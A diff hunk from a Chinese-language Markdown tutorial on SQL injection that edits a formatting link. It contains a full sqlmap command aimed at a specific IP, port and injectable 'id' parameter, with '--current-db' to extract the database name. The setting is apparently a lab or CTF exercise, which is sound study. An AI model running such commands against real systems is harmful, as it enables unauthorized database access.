@@ -34,7 +34,7 @@ https://blog.csdn.net/qq_44720671/article/details/89080240
 
 * 1 检测注入点是否可用
 ```
-输入python [sqlmap.py](http://sqlmap.py/) -u “[http://219.153.49.228:46548/new_list.php?id=1”](http://219.153.49.228:46548/new_list.php?id=1%E2%80%9D) --current-db
+输入python sqlmap.py -u “[http://219.153.49.228:46548/new_list.php?id=1”](http://219.153.49.228:46548/new_list.php?id=1%E2%80%9D) --current-db
 这里引号内是需要注入的网址，“–current-db”则是获取数据库名
 
 ***
